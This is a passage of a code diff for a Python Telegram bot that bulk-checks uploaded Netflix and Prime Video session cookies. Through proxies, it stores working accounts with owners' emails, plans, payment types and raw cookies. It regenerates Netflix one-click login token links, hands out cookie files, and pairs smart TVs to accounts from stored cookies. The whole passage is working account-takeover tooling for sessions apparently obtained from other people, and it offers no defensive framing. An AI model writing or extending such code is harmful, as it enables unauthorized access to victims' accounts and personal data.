+            f.write(v + "\n")
 
 
-def fingerprint(cookie_value):
-    return hashlib.sha1(str(cookie_value).encode("utf-8", "ignore")).hexdigest()
+def fp(value):
+    return hashlib.sha1(str(value).encode("utf-8", "ignore")).hexdigest()
 
 
-def dedupe_content(content, seen):
-    """Return (filtered_netscape_text_or_None, new_fingerprints)."""
+def dedupe_netflix(content, seen):
     bundles = extract_netflix_cookie_bundles(content)
     if not bundles:
         return None, []
-    keep_text = []
-    new_ids = []
-    for bundle in bundles:
-        cookies = bundle.get("cookies") or {}
-        key = cookies.get("NetflixId") or bundle.get("netscape_text", "")
-        fp = fingerprint(key)
-        if fp in seen:
+    keep, new = [], []
+    for b in bundles:
+        key = (b.get("cookies") or {}).get("NetflixId") or b.get("netscape_text", "")
+        h = fp(key)
+        if h in seen:
             continue
-        seen.add(fp)
-        new_ids.append(fp)
-        keep_text.append(bundle.get("netscape_text", ""))
-    if not keep_text:
+        seen.add(h)
+        new.append(h)
+        keep.append(b.get("netscape_text", ""))
+    if not keep:
         return None, []
-    return "\n".join(keep_text) + "\n", new_ids
+    return "\n".join(keep) + "\n", new
+
+
+def dedupe_prime(content, seen):
+    jar = parse_netscape_cookies(normalize_to_netscape(content))
+    key = jar.get("at-main") or jar.get("at-main-av") or jar.get("session-token")
+    if not key:
+        return content, []
+    h = fp(key)
+    if h in seen:
+        return None, []
+    seen.add(h)
+    return content, [h]
 
 
 def safe_name(name):
@@ -3234,14 +3795,14 @@ def safe_name(name):
 
 
 # ----------------------------------------------------------------------
-# Account store
+# Stores
 # ----------------------------------------------------------------------
-def accounts_path(chat_id):
-    return os.path.join(ACC_DIR, f"{chat_id}.json")
+def accounts_path(chat_id, svc):
+    return os.path.join(ACC_DIR, f"{chat_id}_{svc}.json")
 
 
-def load_accounts(chat_id):
-    path = accounts_path(chat_id)
+def load_accounts(chat_id, svc):
+    path = accounts_path(chat_id, svc)
     if not os.path.exists(path):
         return []
     try:
@@ -3252,85 +3813,95 @@ def load_accounts(chat_id):
         return []
 
 
-def save_accounts(chat_id, items):
-    path = accounts_path(chat_id)
+def save_accounts(chat_id, svc, items):
+    path = accounts_path(chat_id, svc)
     tmp = path + ".tmp"
     with open(tmp, "w", encoding="utf-8") as f:
         json.dump(items, f, ensure_ascii=False)
     os.replace(tmp, path)
 
 
-def store_account(chat_id, info, cookie_text, nftoken_data):
+def store_netflix(chat_id, info, cookie_text, nftoken_data):
     token = (nftoken_data or {}).get("token") or ""
     _, plan_label = derive_plan_info(info, True)
     email = normalize_output_value(info.get("email"), "unknown")
     country = normalize_output_value(info.get("countryOfSignup"), "UNKNOWN")
     with ACC_LOCK:
-        items = load_accounts(chat_id)
-        for existing in items:
-            if str(existing.get("email", "")).lower() == str(email).lower():
+        items = load_accounts(chat_id, SVC_NF)
+        for ex in items:
+            if str(ex.get("email", "")).lower() == str(email).lower():
                 return
-        items.append(
-            {
-                "email": email,
-                "country": country,
-                "plan": plan_label,
-                "member_since": format_member_since(info.get("memberSince")),
-                "next_billing": format_display_date(info.get("nextBillingDate")),
-                "payment": normalize_output_value(info.get("paymentMethodType"), "N/A", na_when_false=True),
-                "quality": normalize_output_value(info.get("videoQuality")),
-                "streams": normalize_output_value((info.get("maxStreams") or "").rstrip("}")),
-                "price": normalize_output_value(info.get("planPrice"), "N/A"),
-                "hold_status": normalize_output_value(info.get("holdStatus")),
-                "extra_member": normalize_output_value(info.get("showExtraMemberSection")),
-                "membership_status": normalize_output_value(info.get("membershipStatus")),
-                "profiles": normalize_output_value(info.get("profilesDisplay"), "None"),
-                "profile_count": info.get("profileCount") or 0,
-                "nftoken": token,
-                "expires": (nftoken_data or {}).get("expires_at_utc", ""),
-                "cookie": cookie_text or "",
-                "added": int(time.time()),
-            }
-        )
-        save_accounts(chat_id, items)
+        items.append({
+            "email": email,
+            "country": country,
+            "plan": plan_label,
+            "member_since": format_member_since(info.get("memberSince")),
+            "next_billing": format_display_date(info.get("nextBillingDate")),
+            "payment": normalize_output_value(info.get("paymentMethodType"), "N/A", na_when_false=True),
+            "quality": normalize_output_value(info.get("videoQuality")),
+            "streams": normalize_output_value((info.get("maxStreams") or "").rstrip("}")),
+            "price": normalize_output_value(info.get("planPrice"), "N/A"),
+            "hold_status": normalize_output_value(info.get("holdStatus")),
+            "extra_member": normalize_output_value(info.get("showExtraMemberSection")),
+            "membership_status": normalize_output_value(info.get("membershipStatus")),
+            "profiles": normalize_output_value(info.get("profilesDisplay"), "None"),
+            "profile_count": info.get("profileCount") or 0,
+            "nftoken": token,
+            "expires": (nftoken_data or {}).get("expires_at_utc", ""),
+            "cookie": cookie_text or "",
+            "added": int(time.time()),
+        })
+        save_accounts(chat_id, SVC_NF, items)
+
+
+def store_prime(chat_id, result):
+    user = sanitize(result.get("user") or "unknown")
+    country = sanitize(result.get("country") or "XX").upper()
+    raw = result.get("raw") or ""
+    with ACC_LOCK:
+        items = load_accounts(chat_id, SVC_PV)
+        for ex in items:
+            if ex.get("cookie") == raw:
+                return
+        items.append({
+            "user": user,
+            "country": country,
+            "plan": result.get("plan") or "Prime Video",
+            "paid": result.get("paid") or "YES",
+            "cookie": raw,
+            "added": int(time.time()),
+        })
+        save_accounts(chat_id, SVC_PV, items)
 
 
 # ----------------------------------------------------------------------
-# Checker hooks: unique result dirs, live counters, hit capture
+# Hooks
 # ----------------------------------------------------------------------
-_original_get_timestamp_folder = get_timestamp_folder
+_orig_ts = get_timestamp_folder
 _ts_lock = threading.Lock()
-_ts_counter = [0]
+_ts_n = [0]
 
 
 def get_timestamp_folder():
     with _ts_lock:
-        _ts_counter[0] += 1
-        return datetime.now().strftime("%Y%m%d_%H%M%S") + f"_{_ts_counter[0]}"
+        _ts_n[0] += 1
+        return datetime.now().strftime("%Y%m%d_%H%M%S") + f"_{_ts_n[0]}"
 
 
-def job_by_label(label):
-    with JOBS_LOCK:
-        for job in ACTIVE_JOBS.values():
-            if label.startswith(job["prefix"]):
-                return job
-    return None
-
-
-_original_print_status_message = print_status_message
+_orig_status = print_status_message
 
 
 def print_status_message(status, cookie_file, country=None, plan=None, reason=None):
-    job = job_by_label(cookie_file)
+    job = CURRENT_JOB[0]
     if job is not None:
         with JOBS_LOCK:
             job["done"] += 1
             if status in ("success", "free"):
                 job["hits"] += 1
-    return _original_print_status_message(status, cookie_file, country, plan, reason)
+    return _orig_status(status, cookie_file, country, plan, reason)
 
 
-_original_send_notifications = send_notifications
+_orig_notify = send_notifications
 
 
 def send_notifications(config, info, is_subscribed, output_filename, formatted_cookie, raw_cookie_content, nftoken_data=None):
@@ -3339,16 +3910,20 @@ def send_notifications(config, info, is_subscribed, output_filename, formatted_c
     chat_id = CURRENT_CHAT[0]
     if chat_id:
         try:
-            store_account(chat_id, info, raw_cookie_content, nftoken_data)
+            store_netflix(chat_id, info, raw_cookie_content, nftoken_data)
+            job = CURRENT_JOB[0]
+            if job is not None:
+                plan = (derive_plan_info(info, True)[1]) or "Unknown"
+                pdir = os.path.join(job["out"], sanitize(plan))
+                os.makedirs(pdir, exist_ok=True)
+                write_text_file_safely(os.path.join(pdir, output_filename), formatted_cookie)
         except Exception as exc:
-            log(f"store_account failed: {exc}")
-    return _original_send_notifications(
-        config, info, is_subscribed, output_filename, formatted_cookie, raw_cookie_content, nftoken_data
-    )
+            log(f"store_netflix failed: {exc}")
+    return _orig_notify(config, info, is_subscribed, output_filename, formatted_cookie, raw_cookie_content, nftoken_data)
 
 
 # ----------------------------------------------------------------------
-# Live CPM animation
+# Animation
 # ----------------------------------------------------------------------
 def human(seconds):
     seconds = max(0, int(seconds))
@@ -3361,12 +3936,14 @@ def progress_text(job):
     elapsed = max(time.time() - job["start"], 0.001)
     cpm = int(done / elapsed * 60)
     percent = min(100, int(done / total * 100))
-    filled = int(percent / 10)
+    filled = max(1, int(percent / 10))
     bar = "▰" * filled + "▱" * (10 - filled)
+    spin = SPIN[job["tick"] % len(SPIN)]
+    pulse = PULSE[job["tick"] % len(PULSE)]
     remaining = max(total - done, 0)
     eta = human(remaining / cpm * 60) if cpm > 0 and remaining else "--:--"
     return (
-        "⚡ <b>Checking cookies</b>\n"
+        f"{spin} <b>Checking {SVC_NAME[job['svc']]}</b> {pulse}\n"
         "━━━━━━━━━━━━━━━━━━\n"
         f"{bar} <b>{percent}%</b>\n"
         f"• Processed: <code>{done:,}</code> / <code>{total:,}</code>\n"
@@ -3380,16 +3957,17 @@ def progress_text(job):
 
 def animator(job):
     while not job["stop"].is_set():
+        job["tick"] += 1
         if job["msg_id"]:
             edit_card(job["chat"], job["msg_id"], progress_text(job))
         job["stop"].wait(ANIM_INTERVAL)
 
 
 # ----------------------------------------------------------------------
-# Browser UI
+# Browser
 # ----------------------------------------------------------------------
-def filtered_accounts(chat_id, ftype=None, fval=None):
-    items = load_accounts(chat_id)
+def filtered(chat_id, svc, ftype=None, fval=None):
+    items = load_accounts(chat_id, svc)
     if ftype == "plan" and fval:
         return [a for a in items if a.get("plan") == fval]
     if ftype == "country" and fval:
@@ -3397,30 +3975,19 @@ def filtered_accounts(chat_id, ftype=None, fval=None):
     return items
 
 
-def account_text(acc, pos, total, ftype, fval):
+def netflix_text(acc, pos, total, ftype, fval):
     token = acc.get("nftoken") or ""
     country = acc.get("country") or "UNKNOWN"
     flag = country_code_to_flag(country)
     plan = acc.get("plan") or "Unknown"
-    email = _escape_html(acc.get("email") or "unknown")
-    status = _escape_html(acc.get("membership_status") or "UNKNOWN")
-    count = acc.get("profile_count") or 0
-    profiles = _escape_html(acc.get("profiles") or "None")
-
+    scope = "All" if not ftype else f"{ftype.title()} · {fval}"
     phone = NF_PHONE.format(token) if token else "https://www.netflix.com/"
     tv = NF_TV.format(token) if token else "https://www.netflix.com/"
     pc = NF_PC.format(token) if token else "https://www.netflix.com/"
-
-    scope = "All accounts"
-    if ftype == "plan" and fval:
-        scope = f"Plan · {fval}"
-    elif ftype == "country" and fval:
-        scope = f"Country · {fval}"
-
     lines = [
-        f"✨ <b>{_escape_html(plan).upper()}</b> ACCOUNT ACCESS",
+        f"🎬 <b>{_escape_html(plan).upper()}</b> NETFLIX ACCESS",
         "━━━━━━━━━━━━━━━━━━",
-        f"<blockquote>📧 <b>Email:</b> <code>{email}</code></blockquote>",
+        f"<blockquote>📧 <b>Email:</b> <code>{_escape_html(acc.get('email'))}</code></blockquote>",
         f"<blockquote>🌍 <b>Country:</b> {_escape_html(country)} {flag}</blockquote>",
         f"<blockquote>📦 <b>Plan:</b> <code>{_escape_html(plan)}</code></blockquote>",
         f"<blockquote>📅 <b>Member Since:</b> {_escape_html(acc.get('member_since') or 'UNKNOWN')}</blockquote>",
@@ -3431,8 +3998,8 @@ def account_text(acc, pos, total, ftype, fval):
         f"<blockquote>💰 <b>Price:</b> <code>{_escape_html(acc.get('price') or 'N/A')}</code></blockquote>",
         f"<blockquote>⏸️ <b>Hold Status:</b> {_escape_html(acc.get('hold_status') or 'No')}</blockquote>",
         f"<blockquote>👥 <b>Extra Member:</b> {_escape_html(acc.get('extra_member') or 'No')}</blockquote>",
-        f"<blockquote>🛡️ <b>Membership Status:</b> <code>{status}</code></blockquote>",
-        f"<blockquote>🎭 <b>Profiles ({count}):</b> {profiles}</blockquote>",
+        f"<blockquote>🛡️ <b>Membership Status:</b> <code>{_escape_html(acc.get('membership_status') or 'UNKNOWN')}</code></blockquote>",
+        f"<blockquote>🎭 <b>Profiles ({acc.get('profile_count') or 0}):</b> {_escape_html(acc.get('profiles') or 'None')}</blockquote>",
         "━━━━━━━━━━━━━━━━━━",
         f"📱 Phone Login: {phone if token else '<i>unavailable</i>'}",
         f"📺 TV Login: {tv if token else '<i>unavailable</i>'}",
@@ -3445,47 +4012,87 @@ def account_text(acc, pos, total, ftype, fval):
     return "\n".join(lines)
 
 
-def account_keyboard(acc, pos, total, ftype, fval):
-    token = acc.get("nftoken") or ""
+def prime_text(acc, pos, total, ftype, fval):
+    scope = "All" if not ftype else f"{ftype.title()} · {fval}"
+    return "\n".join([
+        "📺 <b>PRIME VIDEO ACCESS</b>",
+        "━━━━━━━━━━━━━━━━━━",
+        f"<blockquote>👤 <b>User:</b> <code>{_escape_html(acc.get('user'))}</code></blockquote>",
+        f"<blockquote>🌍 <b>Country:</b> {_escape_html(acc.get('country'))} {country_code_to_flag(acc.get('country'))}</blockquote>",
+        f"<blockquote>📦 <b>Plan:</b> <code>{_escape_html(acc.get('plan'))}</code></blockquote>",
+        f"<blockquote>💳 <b>Paid:</b> {_escape_html(acc.get('paid') or 'YES')}</blockquote>",
+        "━━━━━━━━━━━━━━━━━━",
+        "📺 Tap TV Login, then send the 6-character code",
+        "",
+        f"<i>{_escape_html(scope)} — {pos + 1}/{total}</i>",
+    ])
+
+
+def nav_row(pos, total):
+    row = []
+    if pos > 0:
+        row.append({"text": "◀", "callback_data": f"c|v|{pos - 1}"})
+    row.append({"text": f"{pos + 1}/{total}", "callback_data": f"c|v|{pos}"})
+    if pos < total - 1:
+        row.append({"text": "▶", "callback_data": f"c|v|{pos + 1}"})
+    return row
+
+
+def keyboard_for(svc, acc, pos, total, ftype):
     rows = []
-    if token:
-        rows.append(
-            [
+    if svc == SVC_NF:
+        token = acc.get("nftoken") or ""
+        if token:
+            rows.append([
                 {"text": "📱 Phone", "url": NF_PHONE.format(token)},
                 {"text": "📺 TV", "url": NF_TV.format(token)},
                 {"text": "🖥️ PC", "url": NF_PC.format(token)},
-            ]
-        )
-    rows.append(
-        [
-            {"text": "🎬 Filter by plan", "callback_data": "a|m|p"},
-            {"text": "🌍 Filter by country", "callback_data": "a|m|c"},
-        ]
-    )
-    nav = []
-    if pos > 0:
-        nav.append({"text": "◀ Previous", "callback_data": f"a|v|{pos - 1}"})
-    nav.append({"text": f"{pos + 1} / {total}", "callback_data": "a|v|" + str(pos)})
-    if pos < total - 1:
-        nav.append({"text": "Next ▶", "callback_data": f"a|v|{pos + 1}"})
-    rows.append(nav)
+            ])
+    else:
+        rows.append([{"text": "📺 TV Login", "callback_data": f"c|t|{pos}"}])
+    rows.append([
+        {"text": "🎬 Plan", "callback_data": "c|m|p"},
+        {"text": "🌍 Country", "callback_data": "c|m|c"},
+    ])
+    rows.append(nav_row(pos, total))
     last = []
     if ftype:
-        last.append({"text": "↩ Back", "callback_data": f"a|m|{'p' if ftype == 'plan' else 'c'}"})
-        last.append({"text": "✖ Clear filter", "callback_data": "a|x"})
-    last.append({"text": "📄 Cookie", "callback_data": f"a|k|{pos}"})
+        last.append({"text": "↩", "callback_data": f"c|m|{'p' if ftype == 'plan' else 'c'}"})
+        last.append({"text": "✖", "callback_data": "c|x"})
+    last.append({"text": "📄 Cookie", "callback_data": f"c|k|{pos}"})
+    last.append({"text": "🏠", "callback_data": "u|h"})
     rows.append(last)
     return {"inline_keyboard": rows}
 
 
-def show_card(chat_id, idx, message_id=None):
+def ensure_token(chat_id, acc, idx):
+    """Regenerate an expired Netflix token in place."""
+    if acc.get("nftoken"):
+        exp = get_nftoken_expiry_unix(acc.get("expires"))
+        if exp and exp - 60 > int(time.time()):
+            return acc
+    jar = cookies_dict_from_netscape(acc.get("cookie") or "")
+    token_data, _ = create_nftoken(jar, 2)
+    if not has_usable_nftoken(token_data):
+        return acc
+    with ACC_LOCK:
+        items = load_accounts(chat_id, SVC_NF)
+        if idx < len(items):
+            items[idx]["nftoken"] = token_data["token"]
+            items[idx]["expires"] = token_data.get("expires_at_utc", "")
+            save_accounts(chat_id, SVC_NF, items)
+            return items[idx]
+    return acc
+
+
+def render_card(chat_id, svc, idx, message_id=None):
     st = UI_STATE.setdefault(chat_id, {})
-    ftype = st.get("ftype")
-    fval = st.get("fval")
-    items = filtered_accounts(chat_id, ftype, fval)
+    st["svc"] = svc
+    ftype, fval = st.get("ftype"), st.get("fval")
+    items = filtered(chat_id, svc, ftype, fval)
     if not items:
-        text = "📭 <b>No accounts stored yet.</b>\n\nSend a <code>.txt</code> or <code>.zip</code> of cookie files to start checking."
-        kb = {"inline_keyboard": [[{"text": "🎬 Filter by plan", "callback_data": "a|m|p"}, {"text": "🌍 Filter by country", "callback_data": "a|m|c"}]]}
+        text = f"📭 <b>No {SVC_NAME[svc]} accounts stored.</b>\n\nSend a <code>.txt</code> or <code>.zip</code>."
+        kb = {"inline_keyboard": [[{"text": "🏠 Services", "callback_data": "u|h"}]]}
         if message_id:
             edit_card(chat_id, message_id, text, kb)
         else:
@@ -3493,114 +4100,167 @@ def show_card(chat_id, idx, message_id=None):
         return
     idx = max(0, min(int(idx), len(items) - 1))
     acc = items[idx]
-    text = account_text(acc, idx, len(items), ftype, fval)
-    kb = account_keyboard(acc, idx, len(items), ftype, fval)
+    if svc == SVC_NF:
+        acc = ensure_token(chat_id, acc, idx)
+        text = netflix_text(acc, idx, len(items), ftype, fval)
+    else:
+        text = prime_text(acc, idx, len(items), ftype, fval)
+    kb = keyboard_for(svc, acc, idx, len(items), ftype)
     if message_id:
         edit_card(chat_id, message_id, text, kb)
     else:
         send_message(chat_id, text, kb)
 
 
-def show_option_menu(chat_id, kind, message_id):
-    items = load_accounts(chat_id)
+def option_menu(chat_id, svc, kind, message_id):
+    items = load_accounts(chat_id, svc)
     if not items:
-        edit_card(chat_id, message_id, "📭 No accounts stored yet.")
+        edit_card(chat_id, message_id, f"📭 No {SVC_NAME[svc]} accounts.")
         return
-    if kind == "p":
-        key, title = "plan", "🎬 Pick a plan"
-    else:
-        key, title = "country", "🌍 Pick a country"
+    key = "plan" if kind == "p" else "country"
     counts = {}
-    for acc in items:
-        value = acc.get(key) or "UNKNOWN"
-        counts[value] = counts.get(value, 0) + 1
-    options = sorted(counts.items(), key=lambda kv: (-kv[1], kv[0]))
+    for a in items:
+        v = a.get(key) or "UNKNOWN"
+        counts[v] = counts.get(v, 0) + 1
+    opts = sorted(counts.items(), key=lambda kv: (-kv[1], kv[0]))
     st = UI_STATE.setdefault(chat_id, {})
-    st["opts"] = [opt[0] for opt in options]
-    st["opts_kind"] = key
+    st["svc"] = svc
+    st["opts"] = [o[0] for o in opts]
     rows = []
-    for i, (value, count) in enumerate(options):
-        flag = country_code_to_flag(value) if key == "country" else ""
-        label = f"{value} {flag} ({count})".strip()
-        rows.append([{"text": label[:60], "callback_data": f"a|{'P' if key == 'plan' else 'C'}|{i}"}])
-    rows.append([{"text": "✖ Clear filter", "callback_data": "a|x"}])
-    edit_card(chat_id, message_id, f"<b>{title}</b>\n\n{len(items)} account(s) stored.", {"inline_keyboard": rows})
+    for i, (v, c) in enumerate(opts):
+        flag = country_code_to_flag(v) if key == "country" else ""
+        rows.append([{"text": f"{v} {flag} ({c})".strip()[:60],
+                      "callback_data": f"c|{'P' if key == 'plan' else 'C'}|{i}"}])
+    rows.append([{"text": "✖ Clear", "callback_data": "c|x"}])
+    edit_card(chat_id, message_id, f"<b>Pick a {key}</b>", {"inline_keyboard": rows})
+
+
+def services_menu(chat_id, message_id=None):
+    UI_STATE[chat_id] = {"svc": None, "ftype": None, "fval": None}
+    nf = len(load_accounts(chat_id, SVC_NF))
+    pv = len(load_accounts(chat_id, SVC_PV))
+    text = (
+        "🗂 <b>Select a service</b>\n"
+        "━━━━━━━━━━━━━━━━━━\n"
+        f"🎬 Netflix — <code>{nf}</code>\n"
+        f"📺 Prime Video — <code>{pv}</code>\n"
+        "━━━━━━━━━━━━━━━━━━\n"
+        f"🔑 Access: {'admin' if is_admin(chat_id) else 'read-only'}"
+    )
+    kb = {"inline_keyboard": [
+        [{"text": f"🎬 Netflix ({nf})", "callback_data": "u|nf"},
+         {"text": f"📺 Prime ({pv})", "callback_data": "u|pv"}],
+        [{"text": "📊 Stats", "callback_data": "s|1"}, {"text": "❓ Help", "callback_data": "s|2"}],
+    ]}
+    if message_id:
+        edit_card(chat_id, message_id, text, kb)
+    else:
+        send_message(chat_id, text, kb)
+
+
+def do_tv_login(chat_id, idx, code):
+    st = UI_STATE.setdefault(chat_id, {})
+    items = filtered(chat_id, SVC_PV, st.get("ftype"), st.get("fval"))
+    if not (0 <= idx < len(items)):
+        send_message(chat_id, "❌ Account not found.")
+        return
+    acc = items[idx]
+    jar = parse_netscape_cookies(normalize_to_netscape(acc.get("cookie") or ""))
+    if not jar:
+        send_message(chat_id, "❌ Empty cookie.")
+        return
+    proxy = random.choice(proxies_list) if proxies_list else None
+    send_message(chat_id, f"📺 Pairing <code>{_escape_html(code)}</code> → <code>{_escape_html(acc.get('user'))}</code>")
+    res = pair_smart_tv(jar, code, proxy)
+    if res.get("success"):
+        send_message(chat_id,
+                     f"✅ <b>TV activated</b>\n• Device: <code>{_escape_html(res.get('device') or 'Smart TV')}</code>"
+                     f"\n• Account: <code>{_escape_html(acc.get('user'))}</code>")
+    else:
+        send_message(chat_id, f"❌ <b>Failed</b>\n<code>{_escape_html(res.get('error') or 'unknown')}</code>")
 
 
 def handle_callback(cb):
     cb_id = cb.get("id")
-    message = cb.get("message") or {}
-    chat_id = (message.get("chat") or {}).get("id")
-    message_id = message.get("message_id")
+    msg = cb.get("message") or {}
+    chat_id = (msg.get("chat") or {}).get("id")
+    mid = msg.get("message_id")
     data = cb.get("data") or ""
     if not chat_id or not is_authorized(chat_id):
         answer_cb(cb_id, "Not authorized")
         return
-    parts = data.split("|")
-    action = parts[0] if parts else ""
+    p = data.split("|")
+    st = UI_STATE.setdefault(chat_id, {})
     try:
-        if action == "a":
-            kind = parts[1]
-            if kind == "v":
-                answer_cb(cb_id)
-                show_card(chat_id, parts[2], message_id)
-            elif kind == "m":
-                answer_cb(cb_id)
-                show_option_menu(chat_id, parts[2], message_id)
-            elif kind in ("P", "C"):
-                st = UI_STATE.setdefault(chat_id, {})
-                idx = int(parts[2])
-                opts = st.get("opts") or []
-                if idx < 0 or idx >= len(opts):
-                    answer_cb(cb_id, "Expired menu")
-                    return
-                st["ftype"] = "plan" if kind == "P" else "country"
-                st["fval"] = opts[idx]
-                answer_cb(cb_id)
-                show_card(chat_id, 0, message_id)
-            elif kind == "x":
-                st = UI_STATE.setdefault(chat_id, {})
+        if p[0] == "u":
+            answer_cb(cb_id)
+            if p[1] == "h":
+                services_menu(chat_id, mid)
+            else:
+                st["svc"] = p[1]
                 st["ftype"] = None
                 st["fval"] = None
-                answer_cb(cb_id, "Filter cleared")
-                show_card(chat_id, 0, message_id)
-            elif kind == "k":
-                answer_cb(cb_id, "Sending cookie")
-                st = UI_STATE.setdefault(chat_id, {})
-                items = filtered_accounts(chat_id, st.get("ftype"), st.get("fval"))
-                idx = int(parts[2])
-                if 0 <= idx < len(items):
-                    acc = items[idx]
-                    send_bytes(
-                        chat_id,
-                        f"{acc.get('country', 'XX')}_{acc.get('email', 'account')}.txt",
-                        acc.get("cookie") or "",
-                        caption="Netflix cookie",
-                    )
-        else:
+                render_card(chat_id, p[1], 0, mid)
+            return
+        if p[0] != "c":
             answer_cb(cb_id)
+            return
+        svc = st.get("svc") or SVC_NF
+        k = p[1]
+        if k == "v":
+            answer_cb(cb_id)
+            render_card(chat_id, svc, p[2], mid)
+        elif k == "m":
+            answer_cb(cb_id)
+            option_menu(chat_id, svc, p[2], mid)
+        elif k in ("P", "C"):
+            i = int(p[2])
+            opts = st.get("opts") or []
+            if i < 0 or i >= len(opts):
+                answer_cb(cb_id, "Expired")
+                return
+            st["ftype"] = "plan" if k == "P" else "country"
+            st["fval"] = opts[i]
+            answer_cb(cb_id)
+            render_card(chat_id, svc, 0, mid)
+        elif k == "x":
+            st["ftype"] = None
+            st["fval"] = None
+            answer_cb(cb_id, "Cleared")
+            render_card(chat_id, svc, 0, mid)
+        elif k == "k":
+            answer_cb(cb_id, "Sending")
+            items = filtered(chat_id, svc, st.get("ftype"), st.get("fval"))
+            i = int(p[2])
+            if 0 <= i < len(items):
+                a = items[i]
+                who = a.get("email") if svc == SVC_NF else a.get("user")
+                send_bytes(chat_id, f"{a.get('country', 'XX')}_{who}.txt",
+                           a.get("cookie") or "", SVC_NAME[svc])
+        elif k == "t":
+            answer_cb(cb_id)
+            st["pending_code"] = int(p[2])
+            send_message(chat_id, "📺 Send the <b>6-character code</b>.\n<i>/cancel to abort</i>")
     except Exception as exc:
         log(f"callback error: {exc}")
         answer_cb(cb_id, "Error")
 
 
 # ----------------------------------------------------------------------
-# Config / plumbing
+# Config / jobs
 # ----------------------------------------------------------------------
 def build_config(chat_id):
     cfg = copy.deepcopy(DEFAULT_CONFIG)
     cfg["display"]["mode"] = "log"
     cfg["nftoken"] = os.environ.get("NFTOKEN", "both")
     cfg["add_emojis"] = os.environ.get("ADD_EMOJIS", "webhook")
-    cfg["notifications"]["telegram"].update(
-        {
-            "enabled": True,
-            "bot_token": BOT_TOKEN,
-            "chat_id": str(chat_id),
-            "mode": os.environ.get("TG_MODE", "full"),
-            "plans": NOTIFY_PLANS,
-        }
-    )
+    cfg["notifications"]["telegram"].update({
+        "enabled": True,
+        "bot_token": BOT_TOKEN,
+        "chat_id": str(chat_id),
+        "mode": os.environ.get("TG_MODE", "full"),
+        "plans": NOTIFY_PLANS,
+    })
     cfg["retries"]["error_proxy_attempts"] = int(os.environ.get("RETRY_ATTEMPTS", "3") or 3)
     cfg["retries"]["nftoken_attempts"] = int(os.environ.get("NFTOKEN_ATTEMPTS", "1") or 1)
     cfg["performance"]["request_timeout_seconds"] = int(os.environ.get("REQUEST_TIMEOUT", "15") or 15)
@@ -3611,7 +4271,6 @@ def build_config(chat_id):
 
 
 def unpack_upload(raw, filename, prefix, src_dir):
-    """Accept a .zip (unpacked) or a single .txt/.json. Returns list of paths."""
     files = []
     if filename.lower().endswith(".zip"):
         with zipfile.ZipFile(io.BytesIO(raw)) as zf:
@@ -3636,240 +4295,209 @@ def unpack_upload(raw, filename, prefix, src_dir):
     return files
 
 
-def email_from_filename(filename):
-    stem = os.path.splitext(filename)[0]
-    if "_" in stem:
-        return stem.split("_", 1)[1].lower()
-    return stem.lower()
-
-
-def collect_results(before):
-    results_root = "Results"
-    if not os.path.isdir(results_root):
-        return {}
-    new_dirs = [
-        d for d in os.listdir(results_root)
-        if d.startswith("Cookies_Method_") and d not in before
-    ]
-    collected = {}
-    seen_emails = set()
-    for folder in new_dirs:
-        for plan in ALLOWED_FOLDERS:
-            plan_dir = os.path.join(results_root, folder, plan)
-            if not os.path.isdir(plan_dir):
-                continue
-            for fn in sorted(os.listdir(plan_dir)):
-                if not fn.lower().endswith(".txt"):
-                    continue
-                key = email_from_filename(fn)
-                if key in seen_emails:
-                    continue
-                seen_emails.add(key)
-                collected.setdefault(plan, []).append(os.path.join(plan_dir, fn))
-    return collected
-
-
-def build_zip(collected, stamp):
-    out_dir = os.path.join(DONE_DIR, stamp)
-    os.makedirs(out_dir, exist_ok=True)
-    zip_path = os.path.join(out_dir, f"memberships_{stamp}.zip")
-    with zipfile.ZipFile(zip_path, "w", zipfile.ZIP_DEFLATED) as zf:
-        for plan, paths in collected.items():
-            for path in paths:
-                zf.write(path, arcname=f"{plan}/{os.path.basename(path)}")
-    return zip_path
-
-
-def run_job(chat_id, filename, raw):
-    stamp = datetime.now().strftime("%Y%m%d_%H%M%S")
-    prefix = f"j{stamp}_{random.randint(1000, 9999)}_"
-    job_dir = os.path.join(WORK_DIR, prefix)
-    src_dir = os.path.join(job_dir, "src")
-    in_dir = os.path.join(job_dir, "input")
-    os.makedirs(src_dir, exist_ok=True)
-    os.makedirs(in_dir, exist_ok=True)
-
-    try:
-        files = unpack_upload(raw, filename, prefix, src_dir)
-    except zipfile.BadZipFile:
-        send_message(chat_id, "❌ That is not a valid <code>.zip</code> archive.")
-        shutil.rmtree(job_dir, ignore_errors=True)
-        return
-    except Exception as exc:
-        send_message(chat_id, f"❌ Could not read the upload: <code>{_escape_html(exc)}</code>")
-        shutil.rmtree(job_dir, ignore_errors=True)
-        return
-
-    if not files:
-        send_message(chat_id, "❌ No cookie content found. Send a <code>.txt</code> cookie or a <code>.zip</code> of them.")
-        shutil.rmtree(job_dir, ignore_errors=True)
-        return
-
-    seen = load_seen()
-    total_bundles = 0
-    dupes = 0
-    new_fps = []
-    for path in files:
-        try:
-            with open(path, "r", encoding="utf-8", errors="ignore") as fh:
-                content = fh.read()
-        except Exception:
-            continue
-        filtered, fps = dedupe_content(content, seen)
-        if filtered is None:
-            dupes += 1
-            continue
-        new_fps.extend(fps)
-        total_bundles += len(fps)
-        with open(os.path.join(in_dir, os.path.basename(path)), "w", encoding="utf-8") as fh:
-            fh.write(filtered)
-
-    if total_bundles == 0:
-        send_message(
-            chat_id,
-            f"ℹ️ Nothing new. <b>{len(files)}</b> file(s) read, all cookies already checked before "
-            f"(<b>{dupes}</b> duplicate file(s) skipped).",
-        )
-        shutil.rmtree(job_dir, ignore_errors=True)
-        return
-
-    append_seen(new_fps)
-    threads = resolve_threads(chat_id)
-    job = {
-        "prefix": prefix,
-        "chat": chat_id,
-        "total": total_bundles,
-        "done": 0,
-        "hits": 0,
-        "start": time.time(),
-        "stop": threading.Event(),
-        "msg_id": None,
-    }
+def start_job(chat_id, svc, total, label):
+    job = {"prefix": label, "chat": chat_id, "svc": svc, "total": total, "done": 0,
+           "hits": 0, "start": time.time(), "stop": threading.Event(), "msg_id": None,
+           "tick": 0, "out": os.path.join(WORK_DIR, label, "out")}
+    os.makedirs(job["out"], exist_ok=True)
     with JOBS_LOCK:
-        ACTIVE_JOBS[prefix] = job
+        ACTIVE_JOBS[label] = job
         STATE["running"] = len(ACTIVE_JOBS)
-        STATE["threads"] = threads
-    CURRENT_CHAT[0] = chat_id
-
-    head = tg(
-        "sendMessage",
-        chat_id=chat_id,
-        text=(
-            "🚀 <b>Job started</b>\n"
-            f"• Files: <code>{len(files)}</code> (dupes skipped: <code>{dupes}</code>)\n"
-            f"• Cookies: <code>{total_bundles}</code>\n"
